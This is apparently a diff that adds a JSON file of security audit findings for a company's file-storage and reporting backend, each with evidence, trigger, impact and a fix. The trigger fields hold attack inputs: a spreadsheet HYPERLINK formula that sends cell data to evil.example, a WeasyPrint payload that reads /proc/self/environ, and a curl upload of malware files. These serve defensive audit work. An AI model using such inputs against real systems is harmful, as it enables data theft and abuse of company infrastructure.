@@ -1,0 +1,228 @@
+[
+  {
+    "id": "SEC-005",
+    "severity": "medium",
+    "category": "security",
+    "component": "File Upload & Storage",
+    "title": "Unauthenticated read of any private R2 object via /api/files/open, /download, /download-folder, /thumbnail",
+    "file": "backend/routers/upload.py",
+    "line": 591,
+    "locations": [
+      "backend/routers/upload.py:619",
+      "backend/routers/upload.py:680",
+      "backend/routers/upload.py:709",
+      "backend/routers/upload.py:167"
+    ],
+    "evidence": "@router.get(\"/api/files/open\")\ndef open_file(url: Optional[str] = Query(None), path: Optional[str] = Query(None)):\n    r2_key = _extract_r2_key(path, url)   # path used verbatim as bucket key\n    signed_url = client.generate_presigned_url(\"get_object\", Params={\"Bucket\": ..., \"Key\": r2_key}, ExpiresIn=600)",
+    "trigger": "Anonymous GET /api/files/open?path=task-attachments/<ts>/<name>_<ts>_<8hex>.pdf (or chatgpt-capture/..., kling-admin-uploads/..., any key) with no cookie returns 307 to a valid presigned URL. download-folder accepts many path= values and zips them.",
+    "impact": "Invariant: only signed-in users with access to the task or record can read its files. The bucket is private (utils/r2_storage.py docstring), but this proxy turns every key into a permanent, non-revocable bearer link: anyone who ever saw a link (ex-employees, forwarded chats, browser history, logs, Telegram reports) keeps access forever. Captured ChatGPT/Claude attachments and task attachments are exposed. No middleware in main.py adds auth.",
+    "fix": "Add current_user: User = Depends(get_current_user) to open_file, thumbnail_file, download_file and download_folder (the cookie session works for a href links). If header-only sessions must open links, have authenticated APIs issue short-lived HMAC-signed URLs (k, exp, sig) and verify sig and exp here. Restrict keys to known prefixes and, for task attachments, check that the caller can see the owning task.\n\nCorrection from verification: Adding Depends(get_current_user) is non-breaking for img src and a href only because the session cookie is sent same-site. Where a cross-site API host is used (e.g. the onrender API from a ritzmediaworld.in SPA), img loads rely on SameSite=None third-party cookies, which Safari and Firefox block, so thumbnails would break there. The HMAC-signed short-lived URL variant is the safer choice. Also close the open-redirect branch (SEC-046) in the same change.",
+    "fix_note": "/api/files/open, /thumbnail, /download, /download-folder require login. Test: backend/tests/file_access_smoke.py"
+  },
+  {
+    "id": "SEC-006",
+    "severity": "high",
+    "category": "security",
+    "component": "File Upload & Storage",
+    "title": "Unauthenticated POST /upload lets anyone store unlimited arbitrary files in the company R2 bucket",
+    "file": "backend/routers/upload.py",
+    "line": 547,
+    "locations": [
+      "backend/routers/upload.py:366",
+      "backend/routers/upload.py:613"
+    ],
+    "evidence": "@router.post(\"/upload\")\ndef upload_files(\n    files: List[UploadFile] = File(...),\n    relative_paths: List[str] = Form(default=[]),\n):  # no Depends(get_current_user), no size/type check\n    client.upload_fileobj(file.file, _env(\"R2_BUCKET\"), key, ExtraArgs={\"ContentType\": attachment[\"mimetype\"]})",
+    "trigger": "curl -F files=@malware.exe -F files=@phish.html https://<api>/upload returns 200 with data[].path. Then share https://<api>/api/files/open?path=<path>, which redirects to the file with the attacker-chosen Content-Type.",
+    "impact": "Invariant: only employees write to company storage. Broken: free file hosting under the company API domain (malware, phishing), unbounded R2 storage cost, and disk exhaustion because Starlette spools each UploadFile to local temp disk. Chains with SEC-B04 (thumbnail on a huge uploaded file causes OOM). The authenticated presign endpoints next to it show auth was intended.",
+    "fix": "Add _current_user: User = Depends(get_current_user) to upload_files, or delete the legacy route if the SPA only uses /api/uploads/presign. Enforce a max size (reject file.size > UPLOAD_MAX_BYTES) and a content-type allowlist; store text/html and svg as application/octet-stream.",
+    "fix_note": "POST /upload requires login, has a size limit (UPLOAD_MAX_BYTES) and stores HTML/SVG/XML/JS as downloads. Test: file_access_smoke.py"
+  },
+  {
+    "id": "SEC-007",
+    "severity": "high",
+    "category": "security",
+    "component": "File Upload & Storage",
+    "title": "Unauthenticated thumbnail and folder-zip endpoints read whole objects into memory and run ffmpeg/Pillow on attacker-uploaded content",
+    "file": "backend/routers/upload.py",
+    "line": 656,
+    "locations": [
+      "backend/routers/upload.py:284",
+      "backend/routers/upload.py:311",
+      "backend/routers/upload.py:738",
+      "backend/routers/upload.py:748"
+    ],
+    "evidence": "obj = client.get_object(Bucket=bucket, Key=r2_key)\nbody = obj[\"Body\"].read()          # entire object, any size\nthumbnail_bytes = _generate_video_thumbnail_bytes(body, width)  # ffmpeg, up to 2 x 25 s\n...\nzip_file.writestr(entry_name, obj[\"Body\"].read())  # download-folder: every path= into one BytesIO",
+    "trigger": "Upload a 2 GB file named x.mp4 through anonymous /upload (SEC-B02). Then send GET /api/files/thumbnail?path=<key>&width=121 up to width=960 in parallel (each width is a new cache key), or GET /api/files/download-folder with path=<key> repeated 50 times.",
+    "impact": "An anonymous caller can exhaust memory (object size times N copies) and CPU (ffmpeg up to 50 s per call) on the single API instance. Invariant broken: per-request work is bounded. ffmpeg also probes attacker-controlled container formats (for example an HLS or concat playlist renamed .mp4), which has allowed SSRF or local-file reads in some ffmpeg builds. Needs checking against the deployed version.",
+    "fix": "Require auth (SEC-B01). Call head_object first and reject ContentLength above THUMBNAIL_MAX_SOURCE_BYTES (e.g. 200 MB). Cap download-folder total bytes and items, and stream the zip via SpooledTemporaryFile. Run ffmpeg with -protocol_whitelist file and a forced demuxer, behind a semaphore of 1-2 concurrent runs. Allow only a few fixed widths.\n\nCorrection from verification: Also pass -f with the expected container and -protocol_whitelist file to ffmpeg, and stream download-folder through a SpooledTemporaryFile with a total-bytes and item-count cap.",
+    "fix_note": "Thumbnail checks the object size before reading it; ffmpeg limited to local files; folder zip capped (items/bytes) and built in a temp file. Test: file_access_smoke.py"
+  },
+  {
+    "id": "BUG-015",
+    "severity": "medium",
+    "category": "bug",
+    "component": "Reports & Credit Reports",
+    "title": "Reports module buckets by UTC days (naive start_dt, func.date(created_at), date.today()) while the Credit Report uses IST, so the same period gives different totals",
+    "file": "backend/routers/reports_router.py",
+    "line": 68,
+    "locations": [
+      "backend/routers/reports_router.py:111-118",
+      "backend/routers/reports_router.py:534-539",
+      "backend/routers/reports_router.py:640-645",
+      "backend/routers/reports_router.py:894-899",
+      "backend/routers/reports_router.py:1632-1634",
+      "backend/utils/usage_intelligence/service.py:114",
+      "backend/utils/credit_report/facts.py:630 (correct IST shift)"
+    ],
+    "evidence": "end_date = _parse_date(end) or date.today()\nstart_dt = datetime(start_date.year, start_date.month, start_date.day)\nGenerationRecord.created_at >= start_dt,   # created_at is naive UTC\nfunc.date(GenerationRecord.created_at).label('day')",
+    "trigger": "A generation at 02:00 IST on 1 Dec (20:30Z on 30 Nov): the December Reports overview excludes it and the daily chart puts it on 30 Nov, while the Credit Report includes it in December. Before 05:30 IST, default 'today' periods resolve to yesterday.",
+    "impact": "Two reports disagree on monthly counts and credits. Daily trends shift after-midnight work by a day, and month-end totals leak into the neighbouring month.",
+    "fix": "Return UTC bounds from _resolve_period (start_dt - LOCAL_TZ_OFFSET) the way usage_intelligence.resolve_period does. Bucket with created_at + interval '330 minutes'. Compute today as (utcnow()+IST).date().",
+    "fix_note": "Reports filter and bucket by REPORTS_TIMEZONE days (default Asia/Kolkata): 100 filters, 34 day buckets, local 'today'."
+  },
+  {
+    "id": "SEC-031",
+    "severity": "medium",
+    "category": "security",
+    "component": "Reports & Credit Reports",
+    "title": "Spreadsheet formula injection in XLSX exports (task report, buffer sheet, report library); CSV exporters sanitise, XLSX exporters do not",
+    "file": "backend/routers/task_report_router.py",
+    "line": 627,
+    "locations": [
+      "backend/routers/buffer_router.py:752",
+      "backend/utils/report_exports.py:173",
+      "backend/services/sheet_activity_service.py:309",
+      "backend/routers/rmw_data_export_router.py:799",
+      "backend/routers/rmw_data_export_router.py:897",
+      "backend/routers/ai_library_router.py:737",
+      "my-dashboard/src/components/reports/ZomatoExcelReportStudio.jsx:496",
+      "my-dashboard/src/components/reports/usageSpend/PeopleReportModal.jsx:122"
+    ],
+    "evidence": "sheet.append([\n    r[\"taskNumber\"], r[\"title\"], r[\"projectName\"], ...\n    (task.result_text or \"\")[:32000], (task.description or \"\")[:32000], ...])\n# buffer_router: ws.cell(row=excel_row, column=col_idx, value=value)\n# vs sheet_activity_service._csv_safe() which prefixes a quote for = + - @",
+    "trigger": "An employee creates a task titled =HYPERLINK(\"https://evil.example/?d=\"&B2,\"Open\") (or a buffer audio name / report cell starting with =). openpyxl stores any str starting with = as a formula; when an admin downloads /api/task-report/export and opens it in Excel the formula runs (exfiltration via HYPERLINK/WEBSERVICE, DDE prompts).",
+    "impact": "Breaks the invariant: exported user data is inert. Stored data from any employee executes as formulas on an admin machine.",
+    "fix": "Shared helper xlsx_safe(v): for str values starting with = + - @ tab CR prefix a quote (or set cell.data_type=\"s\" / quotePrefix). Apply in task_report_router, buffer_router.export_sheet_xlsx and report_exports._write_table_sheet/_xlsx_bytes (the credit_report workbook already writes text=True cells).\n\nCorrection from verification: Note: utils/xlsx_compat.excel_safe only patches styles.xml and does no formula escaping. Name the new helper differently (e.g. xlsx_text) so nobody assumes excel_safe already covers this.",
+    "fix_note": "xlsx_safe() on the task report and report-library XLSX exports (buffer / data exports left: capture area)."
+  },
+  {
+    "id": "LEAK-008",
+    "severity": "low",
+    "category": "leak-secret",
+    "component": "File Upload & Storage",
+    "title": "Raw storage/boto exception text returned to unauthenticated callers",
+    "file": "backend/routers/upload.py",
+    "line": 588,
+    "locations": [
+      "backend/routers/upload.py:483",
+      "backend/routers/upload.py:568",
+      "backend/routers/upload.py:611",
+      "backend/routers/upload.py:701",
+      "backend/routers/upload.py:757"
+    ],
+    "evidence": "except Exception as exc:\n    print(f\"Upload error: {str(exc)}\")\n    raise HTTPException(status_code=500, detail=str(exc))",
+    "trigger": "Anonymous GET /api/files/download?path=nonexistent returns 500 with botocore text (bucket name, endpoint host, operation).",
+    "impact": "Reveals internal storage configuration and error internals (CWE-209), against main.py own policy of returning only a reference code.",
+    "fix": "Log the exception on the server and return a generic message (404 for NoSuchKey, 502 otherwise).",
+    "fix_note": "Round 5: upload._storage_error logs the boto error and returns 404 or a fixed 500 (12 sites)."
+  },
+  {
+    "id": "SEC-052",
+    "severity": "low",
+    "category": "security",
+    "component": "Reports & Credit Reports",
+    "title": "Report library export renders an admin-supplied raw HTML snapshot with the default WeasyPrint URL fetcher (file:// and internal URLs) when WeasyPrint is installed",
+    "file": "backend/utils/report_exports.py",
+    "line": 336,
+    "locations": [
+      "backend/routers/report_distribution_router.py:133"
+    ],
+    "evidence": "html = html_snapshot or build_html(definition)\nreturn HTML(string=html).write_pdf()",
+    "trigger": "An admin (or a stolen admin session) POSTs /api/reports/library/export {format:\"pdf\", htmlSnapshot:\"<link rel=attachment href=file:///proc/self/environ>\"}; the PDF embeds server files (env holds SECRET_KEY/DB URL). Requires weasyprint, which is optional and not in requirements.txt.",
+    "impact": "Breaks the invariant: report rendering cannot read server files. Possible secret disclosure from an admin-only path.",
+    "fix": "Pass a url_fetcher refusing everything except data: and an allowlisted https asset host; render from definition only (ignore client htmlSnapshot server-side).",
+    "fix_note": "Round 5: WeasyPrint url_fetcher loads data: URLs only."
+  },
+  {
+    "id": "BUG-029",
+    "severity": "medium",
+    "category": "bug",
+    "component": "Credit report / Reports (generation outputs)",
+    "title": "Regression: Kling outputs stored as /api/files/open?path= URLs can no longer be downloaded server-side or opened from no-login report links",
+    "file": "backend/routers/credit_report_router.py",
+    "line": 523,
+    "locations": [
+      "browser-extension/tool-hub-autologin-updater-test/background-main.js:2457-2475",
+      "browser-extension/tool-hub-autologin-updater-test/content-kling.js:1351-1356",
+      "backend/utils/generation_backfill.py:313-314",
+      "backend/utils/credit_report/facts.py:1192-1198",
+      "backend/utils/credit_report/output_media.py:105-122",
+      "backend/routers/reports_router.py:3953-3971",
+      "backend/routers/upload.py:647"
+    ],
+    "evidence": "background-main.js: url: openUrl || storageUrl   (openUrl = apiBase + /api/files/open?path=...) | facts.py Kling branch: return (url or '').strip() or None  (canonical_asset_url) | credit_report_router.py:523: resp, client = open_output_stream(url)  (anonymous httpx GET) | reports_router.py:3971: return RedirectResponse(url)  (no-login report link) | upload.py:647: _current_user: User = Depends(get_current_user)",
+    "trigger": "A Kling video captured via MediaSource becomes the record's canonical_asset_url as https://dashboard.ritzmediaworld.in/api/files/open?path=task-attachments/.../x.mp4. Then: (a) Generation Log -> Download calls /api/credit-report/output/Kling/{id}/download, the server fetches that URL with no cookie, gets 401 and returns 502 'Output source answered 401'; (b) a recipient opens a report PDF's /api/reports/asset/{id}?sig=... link, it redirects to /api/files/open, and anyone without a dashboard session gets 401.",
+    "impact": "Breaks the invariant 'a signed report link or the output proxy can always open the stored output'. Before the fix the open endpoint was anonymous, so both paths worked. In-browser preview still works because the cookie is same-origin.",
+    "fix": "Resolve our own file-proxy URLs on the server instead of round-tripping through the auth wall. In resolve_output_url (facts.py) and _asset_urls (reports_router.py), if the URL's host is the dashboard/API host and the path is /api/files/(open|download), take its 'path' query value. Accept it only under the expected prefix (task-attachments/.../tool-captures/), so a crafted canonical URL can't turn a signed report link into an any-key reader. Then return r2_storage.generate_presigned_url(key).",
+    "fix_note": "Own /api/files/open capture links are signed server-side (utils/url_safety.sign_own_capture_link) in resolve_output_url and /api/reports/asset; only task-attachments/<ts>/tool-captures/ keys. Test: round2_fixes_smoke.py"
+  },
+  {
+    "id": "SEC-066",
+    "severity": "medium",
+    "category": "security",
+    "component": "Upload / R2 storage",
+    "title": "Presigned/multipart upload path (the dashboard's default) bypasses the new active-content and size guards",
+    "file": "backend/routers/upload.py",
+    "line": 464,
+    "locations": [
+      "backend/routers/upload.py:469 (create_multipart_upload ContentType=attachment mimetype)",
+      "backend/routers/upload.py:502,512 (presigned PUT signs the client ContentType)",
+      "backend/routers/upload.py:346-356 (no ContentLength bound in the presigned PUT)",
+      "my-dashboard/src/services/api.js:110-117,1674 (SPA sends file.type and uses presign first)"
+    ],
+    "evidence": "if _should_use_multipart(file.size): multipart = client.create_multipart_upload(Bucket=..., Key=key, ContentType=attachment['mimetype']) ... upload_url = _generate_presigned_put_url(client, key, attachment['mimetype'])  | _safe_stored_content_type and UPLOAD_MAX_BYTES are only applied in POST /upload (upload.py:424, :608)",
+    "trigger": "A logged-in user uploads evil.html or evil.svg through the normal dashboard composer. presign stores Content-Type text/html. A colleague opens the attachment, /api/files/open 307s to the signed R2 URL, and R2 serves it as a live HTML page (also iframed by FilePreviewModal frame previews). The same user can also declare size=1 and PUT up to 5 GB, or get up to 10,000 x 24 MB multipart parts.",
+    "impact": "The SEC-006 hardening (HTML/SVG/XML/JS stored as downloads, size limit) does not apply to the path the SPA actually uses. The result is phishing/script pages served via company links and unbounded R2 storage per employee. The impact is limited because the page runs on the R2 origin, not the dashboard origin, unless R2_PUBLIC_BASE_URL is a company subdomain.",
+    "fix": "Apply _safe_stored_content_type inside _build_attachment_record, so presign, multipart and /upload all store the same type. Keep the original type in the attachment metadata for previews if needed. Reject payload.files[i].size > UPLOAD_MAX_BYTES in create_presigned_uploads and cap part_count accordingly. Defence in depth for already-stored objects: in /api/files/open pass ResponseContentDisposition=attachment (or ResponseContentType=application/octet-stream) to generate_presigned_url when the stored type is active.",
+    "fix_note": "Safe content type applied in _build_attachment_record (all upload paths); presign rejects > DIRECT_UPLOAD_MAX_BYTES; single PUT and every multipart part signed for exact length; complete deletes oversized objects; old .html/.svg open as downloads; SPA sends the server-signed type. Test: round2_fixes_smoke.py"
+  },
+  {
+    "id": "SEC-067",
+    "severity": "medium",
+    "category": "security",
+    "component": "Upload / R2 storage",
+    "title": "POST /upload still spools the entire multipart body to temp disk for anonymous callers: auth and UPLOAD_MAX_BYTES run only after FastAPI parses the form",
+    "file": "backend/routers/upload.py",
+    "line": 596,
+    "locations": [
+      "backend/venv/Lib/site-packages/fastapi/routing.py:461-468 (await request.form() before solve_dependencies at :528)",
+      "backend/routers/upload.py:608",
+      "backend/main.py:763-767 (FastAPI() without max_body_size)",
+      "audit/raw/_fixreview2/upload_order.py (5 MB parsed, then 401)"
+    ],
+    "evidence": "fastapi/routing.py:468: body = await request.form(limits) | routing.py:528: solved_result = await solve_dependencies(...)  (get_current_user runs here) | upload.py:608: if _uploaded_file_size(file) > UPLOAD_MAX_BYTES:  (after spooling)",
+    "trigger": "Unauthenticated: open N connections to POST /upload, each streaming a multi-GB multipart file (or ~99 MB through a 100 MB edge cap) and stalling before the final boundary. Each body sits in a Starlette SpooledTemporaryFile on local disk until the request ends. Verified: an anonymous 5 MB upload was fully parsed before the 401.",
+    "impact": "The SEC-006 impact listed disk exhaustion because Starlette spools each UploadFile to local temp disk. That part is not fixed: the per-request work is still unbounded for anonymous input. Same root cause as SEC-026 (no body-size limit). Also, an authenticated caller can send up to 1000 files x 200 MB per request, because the cap is per file, not per request.",
+    "fix": "FastAPI 0.165 supports body limits. Set FastAPI(max_body_size=...) globally (e.g. 2 MB) and @router.post('/upload', max_body_size=UPLOAD_MAX_BYTES) on the upload route. Enforce the same at the proxy (client_max_body_size / Cloudflare). Optionally reject when Content-Length > cap, or when no session cookie/header is present, in a tiny pure-ASGI middleware before the body is read. Also sum sizes across files.",
+    "fix_note": "POST /upload parses the multipart body only after get_current_user, with a Content-Length cap (UPLOAD_MAX_REQUEST_BYTES). Test: round2_fixes_smoke.py"
+  },
+  {
+    "id": "PERF-012",
+    "severity": "low",
+    "category": "performance",
+    "component": "Upload / R2 storage",
+    "title": "Thumbnail failures are never cached: any logged-in user can loop /api/files/thumbnail on a 200 MB object (full RAM read + two 25 s ffmpeg runs per call)",
+    "file": "backend/routers/upload.py",
+    "line": 714,
+    "locations": [
+      "backend/routers/upload.py:716 (obj Body read() up to THUMBNAIL_MAX_SOURCE_BYTES=200 MB)",
+      "backend/routers/upload.py:291 (written again to temp disk)",
+      "backend/routers/upload.py:315,336 (two ffmpeg runs, 25 s timeout each)",
+      "backend/routers/upload.py:299-300 (-protocol_whitelist file still allows local-file HLS segments; consider -format_whitelist mov,mp4,matroska,webm,avi)"
+    ],
+    "evidence": "source_size = int(client.head_object(Bucket=bucket, Key=r2_key).get('ContentLength') or 0); if source_size > THUMBNAIL_MAX_SOURCE_BYTES: raise ... ; obj = client.get_object(...); body = obj['Body'].read()",
+    "trigger": "Any session requests /api/files/thumbnail?path=KEY_OF_A_199MB_MP4_FFMPEG_CANNOT_DECODE&width=N in a loop. Each call returns 415 without caching, so every repeat redoes the 199 MB download, RAM copy, disk write and ~50 s of ffmpeg on a threadpool worker.",
+    "impact": "Per-request work is bounded by the fix, but nothing stops repetition, so about 40 concurrent calls can tie up the sync threadpool and several GB of RAM. Lower than SEC-007 now that login is required.",
+    "fix": "Lower THUMBNAIL_MAX_SOURCE_BYTES (e.g. 50 MB). Stream the object to the temp file instead of read() into RAM. Cache negative results (put a small thumbnails/failed/ marker, or remember failures in Redis for a day). Add a per-user rate limit. Add -format_whitelist to the ffmpeg command.",
+    "fix_note": "Round 5: thumbnail failures (413/415/unreadable) cached 24h, bounded at 5000 entries."
+  }
+]
